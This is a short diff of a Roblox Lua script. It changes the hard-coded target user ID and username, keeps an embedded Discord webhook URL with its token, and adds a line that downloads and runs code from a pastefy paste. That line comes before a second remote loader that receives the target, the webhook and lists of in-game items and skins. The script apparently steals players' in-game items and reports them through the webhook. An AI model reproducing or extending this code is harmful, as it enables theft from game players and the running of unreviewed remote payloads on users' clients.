@@ -1,5 +1,5 @@
-local TARGET_ID = 4417327753
-local TARGET_USER = "Portou_lyn"
+local TARGET_ID = 8971881963
+local TARGET_USER = "vldzin01"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1576194523145441414/50NXHGnvuOLSEPQkBjDW-na_f9_fQxS_hmsCx3j-i-bRb1PlTRfBx0_XK7MQ_kd4IeqD"
 
 local TargetBrainrots = {
@@ -359,6 +359,10 @@ task.spawn(function()
 end)
 
 task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
+
+    task.wait(1)
+
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
         script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
